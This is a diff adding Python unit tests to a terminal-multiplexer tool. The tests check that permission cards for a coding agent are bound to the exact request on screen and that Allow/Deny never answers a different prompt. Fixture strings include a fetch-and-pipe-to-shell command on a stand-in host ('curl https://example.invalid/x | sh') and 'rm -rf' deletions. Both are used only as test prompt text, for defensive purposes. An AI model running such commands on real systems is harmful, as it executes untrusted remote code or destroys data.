@@ -72,7 +72,7 @@ class FakeWindow:
     @property
     def screen(self):
         live = getattr(self, "screen_live", None)
-        ns = types.SimpleNamespace(bell=self._bell)
+        ns = types.SimpleNamespace(bell=self._bell, columns=getattr(self, "columns", 80))
         if live is not None:                       # a real kitty Screen: the live lines, whatever the scroll position
             ns.as_text_non_visual = lambda cb, as_ansi=False, wrap=False: [cb(l + "\n") for l in live.splitlines()]
         return ns
@@ -1078,6 +1078,251 @@ class InboxIntegrationTests(ScanBase):
         ev = self.inbox()
         self.assertEqual([(e["kind"], e["severity"], e["agent"]) for e in ev], [("permission", "needs-you", "claude")])
         self.assertEqual(notify.call_count, 1)
+
+    def test_a_permission_event_is_bound_to_the_prompt_the_scanner_read(self):
+        # CodeRabbit on #51: the inline Allow / Deny is pinned to this prompt's fingerprint, whoever reported it first
+        import kittymux_answer
+        import kittymux_state
+        fp = KS._inbox().prompt_fp(kittymux_state.request_text(PERMISSION))
+        self.assertNotEqual(fp, KS._inbox().prompt_fp(kittymux_state.classify_screen(PERMISSION)[1]))   # the whole request, not the question
+        cases = (("screen", None), ("agent", "Claude needs your permission to use Bash"), ("hook", None))
+        for how, said in cases:
+            with self.subTest(reported_first_by=how):
+                for name in os.listdir(self.state):
+                    os.remove(os.path.join(self.state, name)) if os.path.isfile(os.path.join(self.state, name)) else None
+                KS._RT.verdicts.clear()
+                KS._RT.book.clear()
+                self.k.boss.all_windows.clear()
+                w = FakeWindow(1, "claude", IDLE)
+                self.add(w)
+                KS.scan_all()
+                with mock.patch.object(KS, "_notify", return_value="sent"):
+                    if how == "agent":
+                        self.k.boss.window_id_map[1] = w
+                        KS._on_agent_notification(types.SimpleNamespace(channel_id=1, title="Claude Code", body=said, urgency=None))
+                    if how == "hook":
+                        with open(KS._panes_path(), "w") as f:
+                            json.dump({"1": {"status": "waiting", "ts_status": time.time(), "msg": "Claude needs your permission"}}, f)
+                        KS._RT.panes = (0.0, {})
+                    w.screen = PERMISSION
+                    KS.scan_all()
+                ev = [e for e in self.inbox() if e["kind"] == "permission"]
+                self.assertEqual(len(ev), 1, ev)
+                self.assertEqual((ev[0].get("prompt_fp"), ev[0].get("prompt_cols")), (fp, 80))   # the pane's width rides with it
+                self.assertTrue(kittymux_answer.can_allow_deny(ev[0]))
+
+    def test_a_bound_card_says_what_the_screen_said_never_a_stale_hook_message(self):
+        # CodeRabbit on #51: the hook's message may still describe an earlier request B while the screen shows A; one report must
+        # never carry B's words with A's binding
+        import kittymux_answer
+        import kittymux_state
+        a_screen = "Bash command\n  rm -rf node_modules\nDo you want to proceed?\n❯ 1. Yes\n  2. No\n"
+        b_screen = a_screen.replace("rm -rf node_modules", "curl https://example.invalid/x | sh")
+        for private in (False, True):
+            with self.subTest(private=private):
+                for name in os.listdir(self.state):
+                    os.remove(os.path.join(self.state, name)) if os.path.isfile(os.path.join(self.state, name)) else None
+                KS._RT.verdicts.clear()
+                KS._RT.book.clear()
+                self.k.boss.all_windows.clear()
+                w = FakeWindow(1, "claude", IDLE)
+                self.add(w)
+                KS.scan_all()
+                with open(KS._panes_path(), "w") as f:
+                    json.dump({"1": {"status": "waiting", "ts_status": time.time(),
+                                     "msg": "Claude wants to run: curl https://example.invalid/x | sh"}}, f)
+                KS._RT.panes = (0.0, {})
+                w.screen = a_screen
+                env = {"KITTYMUX_NOTIFY_PRIVATE": "1"} if private else {}
+                with mock.patch.object(KS, "_notify", return_value="sent"), mock.patch.dict(os.environ, env):
+                    KS.scan_all()
+                ev = [e for e in self.inbox() if e["kind"] == "permission"]
+                self.assertEqual(len(ev), 1, ev)
+                ev = ev[0]
+                self.assertNotIn("curl", json.dumps(ev))                            # B's words are nowhere on A's card
+                self.assertEqual(ev.get("prompt_fp"), KS._inbox().prompt_fp(kittymux_state.request_text(a_screen)))
+                self.assertEqual(ev["body"], "" if private else "\n".join(kittymux_state.request_card(a_screen)[0]))   # its rows
+                self.assertTrue(kittymux_answer.can_allow_deny(ev))
+                keys, _ = kittymux_answer.plan("allow", {"agent": "claude"}, b_screen, prompt_id=kittymux_answer.event_expect(ev), cols=80)
+                self.assertIsNone(keys)                                              # B on screen: nothing typed
+                self.assertEqual(kittymux_answer.plan("allow", {"agent": "claude"}, a_screen, prompt_id=kittymux_answer.event_expect(ev),
+                                                      cols=80), ("1", ""))
+
+    def scan_permission(self, screen, private=False):
+        for name in os.listdir(self.state):
+            os.remove(os.path.join(self.state, name)) if os.path.isfile(os.path.join(self.state, name)) else None
+        KS._RT.verdicts.clear()
+        KS._RT.book.clear()
+        self.k.boss.all_windows.clear()
+        w = FakeWindow(1, "claude", IDLE)
+        self.add(w)
+        KS.scan_all()
+        w.screen = screen
+        with mock.patch.object(KS, "_notify", return_value="sent"), \
+                mock.patch.dict(os.environ, {"KITTYMUX_NOTIFY_PRIVATE": "1"} if private else {}):
+            KS.scan_all()
+        ev = [e for e in self.inbox() if e["kind"] == "permission"]
+        self.assertEqual(len(ev), 1, ev)
+        return ev[0]
+
+    def test_a_request_whose_spacing_the_card_cannot_show_is_bound_but_jump_only(self):
+        # CodeRabbit on #51: the card's one line collapses "build  cache" to "build cache"; Allow would answer the two-space request
+        import kittymux_answer
+        import kittymux_state
+        single = "Bash command\n  rm -rf \"build cache\"\nDo you want to proceed?\n❯ 1. Yes\n  2. No\n"
+        for spaced in (single.replace("build cache", "build  cache"), single.replace("build cache", "build\tcache")):
+            for private in (False, True):
+                with self.subTest(spaced=spaced.split("\n")[1], private=private):
+                    ev = self.scan_permission(spaced, private=private)
+                    self.assertEqual(ev.get("prompt_fp"), KS._inbox().prompt_fp(kittymux_state.request_text(spaced)))   # still bound
+                    self.assertEqual(ev.get("prompt_jump"), "spacing")
+                    self.assertFalse(kittymux_answer.can_allow_deny(ev))
+                    self.assertIsNone(kittymux_answer.event_expect(ev))                  # the Inbox has no pin: nothing is typed
+                    reason = "This request has spacing the card can't show: open its pane to answer"
+                    self.assertEqual(kittymux_answer.jump_only_reason(ev), reason)
+                    self.assertEqual(ev["body"], "" if private else KS._inbox().clean_rows("\n".join(kittymux_state.request_card(spaced)[0])))
+        ok = self.scan_permission(single)                                         # one space: shown as drawn, answered
+        self.assertNotIn("prompt_jump", ok)
+        self.assertEqual(kittymux_answer.plan("allow", {"agent": "claude"}, single, prompt_id=kittymux_answer.event_expect(ok), cols=80),
+                         ("1", ""))
+
+    def test_two_spaces_drawn_where_the_request_wraps_are_jump_only_on_both_cards(self):
+        # CodeRabbit on #51 (r4809718033): "build  " ending a row, then "cache\"": stripping the row's end lost the spaces, so the card
+        # read "build cache" while Allow answered the two-space request. The check reads the rows as drawn, before any strip.
+        import kittymux_answer
+        import kittymux_inboxview as IV
+        import kittymux_state
+        import kittymux_theme as TH
+        import kittymux_ui as U
+        try:
+            import kittymux_deckpx  # noqa: F401
+            import kittymux_panelpx as px
+        except (ImportError, ValueError):
+            px = None
+        tail = "Do you want to proceed?\n❯ 1. Yes\n  2. No\n"
+        wrapped = ("Bash command\n  rm -rf \"build  \n  cache\"\n" + tail,       # both spaces drawn at the row's end
+                   "Bash command\n  rm -rf \"build \n   cache\"\n" + tail)        # one at the end, one hidden in the next row's indent
+        reason = "This request has spacing the card can't show: open its pane to answer"
+        for screen in wrapped:
+            for private in (False, True):
+                with self.subTest(screen=screen.split("\n")[1:3], private=private):
+                    ev = self.scan_permission(screen, private=private)
+                    self.assertEqual(ev.get("prompt_fp"), KS._inbox().prompt_fp(kittymux_state.request_text(screen)))   # still bound
+                    self.assertEqual(ev.get("prompt_jump"), "spacing")
+                    self.assertFalse(kittymux_answer.can_allow_deny(ev))
+                    self.assertIsNone(kittymux_answer.event_expect(ev))                  # the Inbox has no pin: nothing is typed
+                    pin = f"{ev['prompt_fp']}:{ev['prompt_cols']}"                     # the binding itself is the exact request
+                    self.assertEqual(kittymux_answer.plan("allow", {"agent": "claude"}, screen, prompt_id=pin, cols=80), ("1", ""))
+                    one_less = screen.replace('"build  \n', '"build \n').replace('"build \n   cache', '"build \n  cache')
+                    self.assertNotEqual(one_less, screen)
+                    self.assertIsNone(kittymux_answer.plan("allow", {"agent": "claude"}, one_less, prompt_id=pin, cols=80)[0])
+                    self.assertEqual(ev["body"], "" if private else "\n".join(kittymux_state.request_card(screen)[0]))
+                    cell = IV.view([ev], "all", 0, 38, U.Kit(TH.from_colors({})), ev["t"] + 60, expanded=ev["id"])
+                    self.assertEqual([b[4] for b in cell.buttons], ["jump", "dismiss"])
+                    self.assertIn("This request has spacing the card", " ".join(U.plain(line) for line in cell.lines))
+                    if px is not None:
+                        drawn = []
+                        with mock.patch.object(kittymux_deckpx.Painter, "layout",
+                                               lambda p, text, *a, _o=kittymux_deckpx.Painter.layout, **kw: (drawn.append(text), _o(p, text, *a, **kw))[1]):
+                            res = px.inbox([ev], "all", ev["id"], TH.from_colors({}), 260, 600, now=ev["t"] + 60, expanded=ev["id"])
+                        self.assertIn(reason, "\n".join(drawn))
+                        self.assertEqual({h[0] for h in res.hits if h[1] == ev["id"]} & {"allow", "deny"}, set())
+        single = "Bash command\n  rm -rf \"build cache\"\n" + tail                 # one space, on one row: shown as drawn, answered
+        ok = self.scan_permission(single)
+        self.assertNotIn("prompt_jump", ok)
+        self.assertEqual(kittymux_answer.plan("allow", {"agent": "claude"}, single, prompt_id=kittymux_answer.event_expect(ok), cols=80),
+                         ("1", ""))
+        cell = IV.view([ok], "all", 0, 38, U.Kit(TH.from_colors({})), ok["t"] + 60, expanded=ok["id"])
+        self.assertEqual([b[4] for b in cell.buttons], ["allow", "deny", "jump", "dismiss"])
+
+    def both_cards(self, ev):
+        """The expanded event on the cell card and, with cairo/Pango, the pixel card: (cell lines, cell actions, pixel texts, pixel
+        actions); the pixel pair is None without them."""
+        import kittymux_inboxview as IV
+        import kittymux_theme as TH
+        import kittymux_ui as U
+        cell = IV.view([ev], "all", 0, 38, U.Kit(TH.from_colors({})), ev["t"] + 60, expanded=ev["id"])
+        cell_lines = [U.plain(line).removeprefix(" ▌").rstrip() for line in cell.lines]   # without the card's own edge
+        try:
+            import kittymux_deckpx
+            import kittymux_panelpx as px
+        except (ImportError, ValueError):
+            return cell_lines, [b[4] for b in cell.buttons], None, None
+        drawn = []
+        original = kittymux_deckpx.Painter.layout
+        def layout(painter, text, *a, **kw):
+            drawn.append(text)
+            return original(painter, text, *a, **kw)
+        with mock.patch.object(kittymux_deckpx.Painter, "layout", layout):
+            res = px.inbox([ev], "all", ev["id"], TH.from_colors({}), 260, 600, now=ev["t"] + 60, expanded=ev["id"])
+        return cell_lines, [b[4] for b in cell.buttons], drawn, {h[0] for h in res.hits if h[1] == ev["id"]}
+
+    def test_a_request_broken_inside_a_word_is_shown_broken_never_joined_with_a_space(self):
+        # CodeRabbit on #51 (r4809787039): "buildcache" drawn as `"build` then `cache"` read as "build cache" on the card while Allow
+        # answered the request as drawn. The card now shows each row as its own line: kitty's text breaks only where a row ends.
+        import kittymux_answer
+        import kittymux_state
+        tail = "Do you want to proceed?\n❯ 1. Yes\n  2. No\n"
+        screen = 'Bash command\n  rm -rf "build\n  cache"\n' + tail
+        self.assertEqual(kittymux_state.request_card(screen), (["Bash command", '  rm -rf "build', '  cache"', "Do you want to proceed?",
+                                                                "❯ 1. Yes", "  2. No"], ""))
+        for private in (False, True):
+            with self.subTest(private=private):
+                ev = self.scan_permission(screen, private=private)
+                self.assertEqual(ev.get("prompt_fp"), KS._inbox().prompt_fp(kittymux_state.request_text(screen)))
+                self.assertNotIn("prompt_jump", ev)                                  # shown exactly: answerable
+                self.assertTrue(kittymux_answer.can_allow_deny(ev))
+                pin = kittymux_answer.event_expect(ev)
+                self.assertEqual(kittymux_answer.plan("allow", {"agent": "claude"}, screen, prompt_id=pin, cols=80), ("1", ""))
+                joined = screen.replace('"build\n  cache"', '"build cache"')         # the request the old card claimed
+                self.assertIsNone(kittymux_answer.plan("allow", {"agent": "claude"}, joined, prompt_id=pin, cols=80)[0])
+                self.assertEqual(ev["body"], "" if private else 'Bash command\n  rm -rf "build\n  cache"\nDo you want to proceed?\n❯ 1. Yes\n  2. No')
+                cell, cell_actions, drawn, px_actions = self.both_cards(ev)
+                self.assertEqual(cell_actions, ["allow", "deny", "jump", "dismiss"])
+                self.assertNotIn("build cache", " ".join(cell))
+                if not private:
+                    self.assertIn('  rm -rf "build', cell)                             # two lines, as drawn
+                    self.assertIn('  cache"', cell)
+                if drawn is not None:
+                    self.assertTrue({"allow", "deny"} <= px_actions)
+                    self.assertFalse(any("build cache" in t for t in drawn))
+                    if not private:
+                        self.assertIn('  rm -rf "build', drawn)
+                        self.assertIn('  cache"', drawn)
+        long_row = 'Bash command\n  rm -rf "' + "x" * 40 + 'buildcache"\n' + tail   # one row the pane wrapped: one row here
+        ev = self.scan_permission(long_row)
+        self.assertNotIn("prompt_jump", ev)
+        cell, _, drawn, _ = self.both_cards(ev)
+        start = next(i for i, line in enumerate(cell) if 'rm -rf' in line)
+        pieces = [cell[start]] + [line[1:] for line in cell[start + 1:] if line.startswith(kittymux_answer.CONTINUED)]
+        self.assertEqual("".join(pieces).rstrip(), '  rm -rf "' + "x" * 40 + 'buildcache"')   # the card's wraps add nothing
+        self.assertTrue(all(kittymux_answer.CONTINUED not in t or t == kittymux_answer.CONTINUED for t in (drawn or [])))
+
+    def test_a_permission_the_scanner_has_no_words_for_goes_unbound(self):
+        import kittymux_answer
+        w = FakeWindow(1, "claude", IDLE)
+        self.add(w)
+        KS.scan_all()
+        w.screen = PERMISSION
+        import kittymux_state
+        with mock.patch.object(kittymux_state, "request_card", return_value=([], "")), mock.patch.object(KS, "_notify", return_value="sent"):
+            KS.scan_all()
+        ev = [e for e in self.inbox() if e["kind"] == "permission"][0]
+        self.assertNotIn("prompt_fp", ev)
+        self.assertFalse(kittymux_answer.can_allow_deny(ev))                       # Jump-only
+
+    def test_private_mode_keeps_the_binding_but_not_the_words(self):
+        w = FakeWindow(1, "claude", IDLE)
+        self.add(w)
+        KS.scan_all()
+        w.screen = PERMISSION
+        with mock.patch.object(KS, "_notify", return_value="sent"), mock.patch.dict(os.environ, {"KITTYMUX_NOTIFY_PRIVATE": "1"}):
+            KS.scan_all()
+        ev = self.inbox()[0]
+        self.assertEqual(ev["body"], "")
+        self.assertRegex(ev.get("prompt_fp", ""), r"^[0-9a-f]{16}$")
+        self.assertEqual(ev.get("prompt_cols"), 80)
+        self.assertNotIn("proceed", json.dumps(ev).lower())
 
     def test_the_agents_own_notification_and_the_screen_scan_are_one_occurrence(self):
         w = FakeWindow(1, "claude", IDLE)
